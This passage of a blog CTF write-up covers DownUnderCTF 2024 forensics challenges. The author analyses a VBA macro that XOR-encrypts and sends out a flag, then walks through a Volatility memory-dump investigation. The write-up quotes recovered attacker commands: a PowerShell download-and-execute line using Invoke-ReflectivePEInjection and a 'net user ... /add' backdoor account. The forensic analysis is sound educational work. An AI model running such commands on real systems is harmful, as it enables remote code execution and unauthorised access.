+    E <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"Forensics"</span>
+    U <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">forensics</span>(E)
+    V <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">totalyFine</span>(U)
+    J <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"http://play.duc.tf/"</span> <span style="color:var(--astro-code-token-keyword)">+</span> V
+    superThing (J)
+    
+<span style="color:var(--astro-code-token-keyword)">End Sub</span>
+
+<span style="color:var(--astro-code-token-keyword)">Public Function </span><span style="color:var(--astro-code-token-function)">doThing</span>(B <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>, C <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>) <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> I <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">Long</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> A <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">For</span> I <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">1</span> <span style="color:var(--astro-code-token-keyword)">To</span> <span style="color:var(--astro-code-token-function)">Len</span>(B)
+        A <span style="color:var(--astro-code-token-keyword)">=</span> A <span style="color:var(--astro-code-token-keyword)">&amp;</span> <span style="color:var(--astro-code-token-function)">Chr</span>(<span style="color:var(--astro-code-token-function)">Asc</span>(<span style="color:var(--astro-code-token-function)">Mid</span>(B, I, <span style="color:var(--astro-code-token-constant)">1</span>)) <span style="color:var(--astro-code-token-keyword)">Xor</span> <span style="color:var(--astro-code-token-function)">Asc</span>(<span style="color:var(--astro-code-token-function)">Mid</span>(C, (I <span style="color:var(--astro-code-token-keyword)">-</span> <span style="color:var(--astro-code-token-constant)">1</span>) <span style="color:var(--astro-code-token-keyword)">Mod</span> <span style="color:var(--astro-code-token-function)">Len</span>(C) <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-constant)">1</span>, <span style="color:var(--astro-code-token-constant)">1</span>)))
+    <span style="color:var(--astro-code-token-keyword)">Next</span> I
+    doThing <span style="color:var(--astro-code-token-keyword)">=</span> A
+<span style="color:var(--astro-code-token-keyword)">End Function</span>
+
+<span style="color:var(--astro-code-token-keyword)">Public Function </span><span style="color:var(--astro-code-token-function)">superThing</span>(ByVal A <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>) <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">With</span> <span style="color:var(--astro-code-token-function)">CreateObject</span>(<span style="color:var(--astro-code-token-string-expression)">"MSXML2.ServerXMLHTTP.6.0"</span>)
+        .Open <span style="color:var(--astro-code-token-string-expression)">"GET"</span>, A,<span style="color:var(--astro-code-token-constant)"> False</span>
+        .Send
+        superThing <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">StrConv</span>(.responseBody, vbUnicode)
+    <span style="color:var(--astro-code-token-function)">End</span> <span style="color:var(--astro-code-token-keyword)">With</span>
+<span style="color:var(--astro-code-token-keyword)">End Function</span>
+
+<span style="color:var(--astro-code-token-keyword)">Public Function </span><span style="color:var(--astro-code-token-function)">something</span>(B <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>) <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> I <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">Long</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> A <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">For</span> I <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">1</span> <span style="color:var(--astro-code-token-keyword)">To</span> <span style="color:var(--astro-code-token-function)">Len</span>(inputText)
+        A <span style="color:var(--astro-code-token-keyword)">=</span> A <span style="color:var(--astro-code-token-keyword)">&amp;</span> WorksheetFunction.<span style="color:var(--astro-code-token-function)">Dec2Bin</span>(<span style="color:var(--astro-code-token-function)">Asc</span>(<span style="color:var(--astro-code-token-function)">Mid</span>(B, I, <span style="color:var(--astro-code-token-constant)">1</span>)))
+    <span style="color:var(--astro-code-token-keyword)">Next</span> I
+    something <span style="color:var(--astro-code-token-keyword)">=</span> A
+<span style="color:var(--astro-code-token-keyword)">End Function</span>
+
+<span style="color:var(--astro-code-token-keyword)">Public Function </span><span style="color:var(--astro-code-token-function)">forensics</span>(B <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>) <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> A() <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">Byte</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> I <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">Integer</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> C <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    A <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">StrConv</span>(B, vbFromUnicode)
+    <span style="color:var(--astro-code-token-keyword)">For</span> I <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">LBound</span>(A) <span style="color:var(--astro-code-token-keyword)">To</span> <span style="color:var(--astro-code-token-function)">UBound</span>(A)
+        C <span style="color:var(--astro-code-token-keyword)">=</span> C <span style="color:var(--astro-code-token-keyword)">&amp;</span> <span style="color:var(--astro-code-token-function)">CStr</span>(<span style="color:var(--astro-code-token-function)">A</span>(I)) <span style="color:var(--astro-code-token-keyword)">&amp;</span> <span style="color:var(--astro-code-token-string-expression)">" "</span>
+    <span style="color:var(--astro-code-token-keyword)">Next</span> I
+    C <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">Trim</span>(C)
+    forensics <span style="color:var(--astro-code-token-keyword)">=</span> C
+<span style="color:var(--astro-code-token-keyword)">End Function</span>
+</code></pre>
+<p>It looks like <code>macro1</code> is executed first inside the macro file.</p>
+<p>Here, it seems to send GET requests to several URLs (the <code>superThing</code> function) and perform string manipulation.</p>
+<pre class="astro-code" data-language="vb" tabindex="0"><code class="language-visual">N <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">importantThing</span>()
+K <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"Yes"</span>
+S <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"Mon"</span>
+U <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">forensics</span>(K)
+V <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">totalyFine</span>(U)
+D <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"Ma"</span>
+J <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"https://play.duc.tf/"</span> <span style="color:var(--astro-code-token-keyword)">+</span> V
+superThing (J)
+J <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"http://flag.com/"</span>
+superThing (J)
+G <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"key"</span>
+J <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"http://play.duc.tf/"</span>
+superThing (J)
+J <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"http://en.wikipedia.org/wiki/Emu_War"</span>
+superThing (J)
+N <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">importantThing</span>()
+Path <span style="color:var(--astro-code-token-keyword)">=</span> ThisWorkbook.Path <span style="color:var(--astro-code-token-keyword)">&amp;</span> <span style="color:var(--astro-code-token-string-expression)">"\flag.xlsx"</span>
+<span style="color:var(--astro-code-token-keyword)">Set </span>wb <span style="color:var(--astro-code-token-keyword)">=</span> Workbooks.<span style="color:var(--astro-code-token-function)">Open</span>(Path)
+<span style="color:var(--astro-code-token-keyword)">Dim</span> valueA1 <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">Variant</span>
+valueA1 <span style="color:var(--astro-code-token-keyword)">=</span> wb.<span style="color:var(--astro-code-token-function)">Sheets</span>(<span style="color:var(--astro-code-token-constant)">1</span>).<span style="color:var(--astro-code-token-function)">Range</span>(<span style="color:var(--astro-code-token-string-expression)">"A1"</span>).Value
+<span style="color:var(--astro-code-token-function)">MsgBox</span> valueA1
+wb.Close SaveChanges:<span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-constant)">False</span>
+F <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"gic"</span>
+N <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">importantThing</span>()
+Q <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"Flag: "</span> <span style="color:var(--astro-code-token-keyword)">&amp;</span> valueA1
+H <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"Try Harder"</span>
+U <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">forensics</span>(H)
+V <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">totalyFine</span>(U)
+J <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"http://downunderctf.com/"</span> <span style="color:var(--astro-code-token-keyword)">+</span> V
+superThing (J)
+W <span style="color:var(--astro-code-token-keyword)">=</span> S <span style="color:var(--astro-code-token-keyword)">+</span> G <span style="color:var(--astro-code-token-keyword)">+</span> D <span style="color:var(--astro-code-token-keyword)">+</span> F
+O <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">doThing</span>(Q, W)
+M <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">anotherThing</span>(O, W)
+A <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">something</span>(O)
+Z <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">forensics</span>(O)
+N <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">importantThing</span>()
+P <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"Pterodactyl"</span>
+U <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">forensics</span>(P)
+V <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">totalyFine</span>(U)
+J <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"http://play.duc.tf/"</span> <span style="color:var(--astro-code-token-keyword)">+</span> V
+superThing (J)
+T <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">totalyFine</span>(Z)
+<span style="color:var(--astro-code-token-function)">MsgBox</span> T
+J <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"http://downunderctf.com/"</span> <span style="color:var(--astro-code-token-keyword)">+</span> T
+superThing (J)
+N <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">importantThing</span>()
+E <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"Forensics"</span>
+U <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">forensics</span>(E)
+V <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">totalyFine</span>(U)
+J <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"http://play.duc.tf/"</span> <span style="color:var(--astro-code-token-keyword)">+</span> V
+superThing (J)
+</code></pre>
+<p>If you inspect the HTTP requests, you can see that several requests include hyphen-separated byte sequences generated by the <code>forensics</code> and <code>totalyFine</code> functions.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240711071929428.png" alt="image-20240711071929428"></p>
+<p>Most of them are meaningless strings like <code>Try Harder</code>, but one piece of data looks like it is actually being encrypted.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240711072224376.png" alt="image-20240711072224376"></p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240711072320426.png" alt="image-20240711072320426"></p>
+<p>If you arrange the packets chronologically, this byte sequence appears in the second-to-last request.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240711072421273.png" alt="image-20240711072421273"></p>
+<p>This is the value generated by the following code, and it seems very likely that it is the encrypted flag.</p>
+<p>Here, the flag obtained from the sheet is most likely being XORed with some key by the <code>doThing</code> function.</p>
+<pre class="astro-code" data-language="vb" tabindex="0"><code class="language-visual">Q <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"Flag: "</span> <span style="color:var(--astro-code-token-keyword)">&amp;</span> valueA1
+<span style="color:var(--astro-code-token-keyword)">***</span>
+W <span style="color:var(--astro-code-token-keyword)">=</span> S <span style="color:var(--astro-code-token-keyword)">+</span> G <span style="color:var(--astro-code-token-keyword)">+</span> D <span style="color:var(--astro-code-token-keyword)">+</span> F
+O <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">doThing</span>(Q, W)
+<span style="color:var(--astro-code-token-keyword)">***</span>
+Z <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">forensics</span>(O)
+<span style="color:var(--astro-code-token-keyword)">***</span>
+T <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">totalyFine</span>(Z)
+<span style="color:var(--astro-code-token-function)">MsgBox</span> T
+J <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"http://downunderctf.com/"</span> <span style="color:var(--astro-code-token-keyword)">+</span> T
+superThing (J)
+</code></pre>
+<p>Also, the XOR key used here, <code>S + G + D + F</code>, is written in plaintext without any trick, so I was able to get the flag directly.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240711204449070.png" alt="image-20240711204449070"></p>
+<h2 id="lost-in-memoryforensic">Lost in Memory(Forensic)</h2>
+<blockquote>
+<p>Looks like one of our Emu soldiers ran something on an Outpost machine and now it's doing strange things. We took a memory dump as a precaution. Can you tell us whats going on?</p>
+<p>This challenge has four parts to combine into the final flag with <code>_</code> between each answer. Find all four answers and combine them into the flag as all lower case like <code>DUCTF{answer1_answer2_answer3_answer4}</code> eg. <code>DUCTF{malicious.xlsm_invoke-mimikatz_malware.exe-malware2.exe_strong-password123}</code></p>
+<ol>
+<li>What was the name of the malicious executable? eg <code>malicious.xlsm</code></li>
+<li>What was the name of the powershell module used? eg <code>invoke-mimikatz</code></li>
+<li>What were the names of the two files executed from the malicious executable (In alphabetical order with - in between and no spaces)? eg <code>malware.exe-malware2.exe</code></li>
+<li>What was the password of the new account created through powershell? eg <code>strong-password123</code></li>
+</ol>
+</blockquote>
+<p>The challenge provides a memory dump as the artifact.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240711211954638.png" alt="image-20240711211954638"></p>
+<p>It seems that you can get the flag by analyzing this dump and finding four keywords.</p>
+<h3 id="task-1">Task 1</h3>
+<p>First, I needed to find the suspicious executable.</p>
+<p>For now, I scanned the processes with <code>vol3 -f ./EMU-OUTPOST.raw windows.psscan</code>.</p>
+<p>The process scan did not reveal anything suspicious, but when I checked the command lines with <code>vol3 -f ./EMU-OUTPOST.raw windows.cmdline.CmdLine</code>, I found suspicious files such as <code>C:\Users\emu\Desktop\Monke\Monke.xlsm</code> and <code>C:\Users\emu\Downloads\monkey.doc.ps1</code>.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240711212240659.png" alt="image-20240711212240659"></p>
+<h3 id="task-2">Task 2</h3>
+<p>Next, I needed to identify the suspicious PowerShell module that had been loaded.</p>
+<p>For now, I dumped the PowerShell processes.</p>
+<p>There are the following three processes.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240711220253029.png" alt="image-20240711220253029"></p>
+<p>I dumped the processes with the following commands.</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">vol3</span> <span style="color:var(--astro-code-token-string)">-o</span> <span style="color:var(--astro-code-token-string)">/tmp</span> <span style="color:var(--astro-code-token-string)">-f</span> <span style="color:var(--astro-code-token-string)">./EMU-OUTPOST.raw</span> <span style="color:var(--astro-code-token-string)">windows.memmap</span> <span style="color:var(--astro-code-token-string)">--dump</span> <span style="color:var(--astro-code-token-string)">--pid</span> <span style="color:var(--astro-code-token-constant)">1136</span>
+<span style="color:var(--astro-code-token-function)">vol3</span> <span style="color:var(--astro-code-token-string)">-o</span> <span style="color:var(--astro-code-token-string)">/tmp</span> <span style="color:var(--astro-code-token-string)">-f</span> <span style="color:var(--astro-code-token-string)">./EMU-OUTPOST.raw</span> <span style="color:var(--astro-code-token-string)">windows.memmap</span> <span style="color:var(--astro-code-token-string)">--dump</span> <span style="color:var(--astro-code-token-string)">--pid</span> <span style="color:var(--astro-code-token-constant)">3268</span>
+<span style="color:var(--astro-code-token-function)">vol3</span> <span style="color:var(--astro-code-token-string)">-o</span> <span style="color:var(--astro-code-token-string)">/tmp</span> <span style="color:var(--astro-code-token-string)">-f</span> <span style="color:var(--astro-code-token-string)">./EMU-OUTPOST.raw</span> <span style="color:var(--astro-code-token-string)">windows.memmap</span> <span style="color:var(--astro-code-token-string)">--dump</span> <span style="color:var(--astro-code-token-string)">--pid</span> <span style="color:var(--astro-code-token-constant)">2520</span>
+</code></pre>
+<p>When I analyzed the dump of PID 1136 among these, I confirmed that the following code was being executed: <code>Start-Job -ScriptBlock {iex (New-Object net.webclient).Downloadstring('http://192.168.57.166/reflective/reflect.ps1'); Invoke-ReflectivePEInjection -PEUrl http://192.168.57.166/documents/emu.dll};Start-Job -ScriptBlock {iex (New-Object net.webclient).Downloadstring('http://192.168.57.166/reflective/reflect.ps1'); Invoke-ReflectivePEInjection -PEUrl http://192.168.57.166/documents/kiwi.dll}</code>.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240711220602875.png" alt="image-20240711220602875"></p>
+<h3 id="task-3">Task 3</h3>
+<p>Next, I had to identify the two files called from the malicious executable.</p>
+<p>To be honest, this part required some guessing, but <code>emu.dll</code>, <code>monkey.dll</code>, and <code>kiwi.dll</code>, which appeared in the grep results above, looked like candidate answers.</p>
+<h3 id="task-4">Task 4</h3>
+<p>Finally, I needed to identify the password of the account that had been created.</p>
+<p>I was completely stuck here, but after reading the writeup, it seems that by searching the PowerShell process dump for places where further PowerShell commands were being issued, it was possible to obtain obfuscated code.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240712000616138.png" alt="image-20240712000616138"></p>
+<p>Analyzing this in CyberChef shows that it executes <code>net user admin 5up3r-5ecur3 /add</code>.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240712001107359.png" alt="image-20240712001107359"></p>
+<p>The final correct flag was <code>DUCTF{monkey.doc.ps1_invoke-reflectivepeinjection_emu.dll-kiwi.dll_5up3r-5ecur3}</code>.</p>
+<h2 id="summary">Summary</h2>
+<p>I spent too much time on easy problems, so I want to get better at solving them quickly as well.</p>
+</div><section class="comments" aria-labelledby="comments-title" data-astro-cid-nuen6n26><div class="comments-heading" data-astro-cid-nuen6n26><h2 id="comments-title" data-astro-cid-nuen6n26><svg xmlns="http://www.w3.org/2000/svg" width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-message-square" aria-hidden="true" data-astro-cid-nuen6n26="true"><path d="M22 17a2 2 0 0 1-2 2H6.828a2 2 0 0 0-1.414.586l-2.202 2.202A.71.71 0 0 1 2 21.286V5a2 2 0 0 1 2-2h16a2 2 0 0 1 2 2z"></path></svg>Comments</h2><a href="https://github.com/kash1064/Kaeru-no-Himitsukichi-Public/discussions" lang="en" data-astro-cid-nuen6n26>GitHub Discussions <svg xmlns="http://www.w3.org/2000/svg" width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-up-right" aria-hidden="true" data-astro-cid-nuen6n26="true"><path d="M7 7h10v10"></path><path d="M7 17 17 7"></path></svg></a></div><p data-astro-cid-nuen6n26>Sign in with GitHub to comment.</p><div id="comments" class="giscus" data-repo="kash1064/Kaeru-no-Himitsukichi-Public" data-repo-id="R_kgDOIVBBDA" data-category="Announcements" data-category-id="DIC_kwDOIVBBDM4C7HMf" data-mapping="specific" data-term="ctf-ductf-2024-en" data-strict="1" data-lang="en" data-reactions-enabled="1" data-emit-metadata="0" data-input-position="top" data-loading="lazy" data-astro-cid-nuen6n26></div></section><script type="module">var e=document.documentElement,t=`https://giscus.app`,n=()=>e.dataset.theme===`dark`?`dark_dimmed`:`light`;document.querySelectorAll(`.comments .giscus`).forEach(r=>{function i(){r.querySelector(`iframe`)?.contentWindow?.postMessage({giscus:{setConfig:{theme:n()}}},t)}function a(n){n.origin===t&&n.data?.giscus?.resizeHeight&&n.source===r.querySelector(`iframe`)?.contentWindow&&(window.removeEventListener(`message`,a),i(),new MutationObserver(i).observe(e,{attributeFilter:[`data-theme`]}))}window.addEventListener(`message`,a);let o=document.createElement(`script`);o.src=t+`/client.js`,o.async=!0,o.crossOrigin=`anonymous`,Object.assign(o.dataset,r.dataset,{theme:n()}),o.onerror=()=>{window.removeEventListener(`message`,a),r.textContent=e.lang===`en`?`Could not load comments.`:`コメントを読み込めませんでした。`},r.after(o)});</script></article></main><footer class="site-footer" data-astro-cid-nns7i3if><div class="wrap" data-astro-cid-nns7i3if><section class="footer-profile" aria-label="About the author" data-astro-cid-nns7i3if><img class="site-icon" src="/icon.png" width="88" height="88" alt="" loading="lazy" data-astro-cid-nns7i3if><div class="identity" data-astro-cid-nns7i3if><h2 lang="ja" data-astro-cid-nns7i3if>かしわば</h2><span data-astro-cid-nns7i3if>@kash1064</span></div><p data-astro-cid-nns7i3if>I used to work in reverse engineering. Now I’m exploring local LLMs. I’m a fan of WinDbg and antivirus software.</p><a class="more" href="/about/" lang="en" data-astro-cid-nns7i3if>Profile <svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-right" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="M5 12h14"></path><path d="m12 5 7 7-7 7"></path></svg></a></section><nav class="footer-links" aria-label="Links" lang="en" data-astro-cid-nns7i3if><h2 data-astro-cid-nns7i3if>Links</h2><a href="https://github.com/kash1064" rel="me" data-astro-cid-nns7i3if>GitHub <svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-up-right" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="M7 7h10v10"></path><path d="M7 17 17 7"></path></svg></a><a href="https://x.com/kash1064" rel="me" data-astro-cid-nns7i3if>X <svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-up-right" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="M7 7h10v10"></path><path d="M7 17 17 7"></path></svg></a><a href="/rss.xml" data-astro-cid-nns7i3if>RSS <svg xmlns="http://www.w3.org/2000/svg" width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-rss" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="M4 11a9 9 0 0 1 9 9"></path><path d="M4 4a16 16 0 0 1 16 16"></path><circle cx="5" cy="19" r="1"></circle></svg></a></nav><div class="footer-base" data-astro-cid-nns7i3if><a href="/" class="copyright" lang="ja" data-astro-cid-nns7i3if>© 2026 かえるのひみつきち</a><a href="#top" lang="en" data-astro-cid-nns7i3if>Back to top <svg xmlns="http://www.w3.org/2000/svg" width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-up" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="m5 12 7-7 7 7"></path><path d="M12 19V5"></path></svg></a></div></div></footer><dialog id="search" aria-label="Search articles" data-index="/search.json"><div class="search-box"><svg xmlns="http://www.w3.org/2000/svg" width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-search" aria-hidden="true"><path d="m21 21-4.34-4.34"></path><circle cx="11" cy="11" r="8"></circle></svg><input autofocus type="search" aria-label="Keyword" placeholder="Title, description or tag"><form method="dialog"><button class="icon-button" aria-label="Close"><svg xmlns="http://www.w3.org/2000/svg" width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-x" aria-hidden="true"><path d="M18 6 6 18"></path><path d="m6 6 12 12"></path></svg></button></form></div><p class="search-status" role="status"></p><div class="results"></div></dialog><script type="module">var e=document.documentElement,t=document.querySelector(`.theme`);t.setAttribute(`aria-pressed`,String(e.dataset.theme===`dark`)),t.onclick=()=>{e.dataset.theme=e.dataset.theme===`dark`?`light`:`dark`,t.setAttribute(`aria-pressed`,String(e.dataset.theme===`dark`));try{localStorage.setItem(`theme`,e.dataset.theme)}catch{}};var n=document.querySelector(`.nav-toggle`),r=document.querySelector(`nav`);function i(e){r.classList.toggle(`open`,e),n.setAttribute(`aria-expanded`,String(e))}n.onclick=()=>i(!r.classList.contains(`open`)),document.addEventListener(`click`,e=>{e.target instanceof Node&&!n.contains(e.target)&&i(!1)});var a=document.querySelector(`#search`),o=a.querySelector(`input`),s=a.querySelector(`.results`),c=a.querySelector(`.search-status`),l=e.lang===`en`,u,d=e=>e.normalize(`NFKC`).toLowerCase();function f(){if(!u)return;let e=d(o.value).trim().split(/\s+/),t=u.filter(t=>{let n=d([t.title,t.description,...t.tags].join(` `));return e.every(e=>n.includes(e))});c.textContent=l?`${t.length} results`:`${t.length} 件の記事`,s.replaceChildren(...t.map(e=>{let t=document.createElement(`a`);t.href=e.url,t.textContent=e.title;let n=document.createElement(`small`);return n.textContent=[e.date,...e.tags].join(` · `),t.append(n),t})),s.scrollTop=0}async function p(){if(i(!1),a.showModal(),o.focus(),!u){c.textContent=l?`Loading…`:`読み込み中…`;try{let e=await fetch(a.dataset.index);if(!e.ok)throw Error();u=await e.json(),f()}catch{c.textContent=l?`Could not load the article index.`:`記事を読み込めませんでした。`}}}document.querySelector(`.search-opener`).onclick=p,a.addEventListener(`click`,e=>{e.target===a&&a.close()}),o.oninput=f,o.onkeydown=e=>{e.key===`Enter`&&!e.isComposing&&s.querySelector(`a`)?.click()},document.addEventListener(`keydown`,e=>{e.key===`Escape`&&i(!1),e.key!==`/`||a.open||e.ctrlKey||e.metaKey||e.target instanceof HTMLElement&&e.target.closest(`input, textarea, select, [contenteditable]`)||(e.preventDefault(),p())});</script></body></html><script type="module">document.querySelectorAll(`.prose pre`).forEach(e=>{let t=document.createElement(`button`),n=document.documentElement.lang===`en`,r=n?`Copy`:`コピー`;t.textContent=r,t.onclick=async()=>{try{await navigator.clipboard.writeText(e.querySelector(`code`)?.textContent||``),t.textContent=n?`Copied`:`コピーしました`}catch{t.textContent=n?`Copy failed`:`コピーできませんでした`}setTimeout(()=>t.textContent=r,1800)};let i=document.createElement(`div`);i.className=`code-block`,e.replaceWith(i),i.append(t,e)});</script>
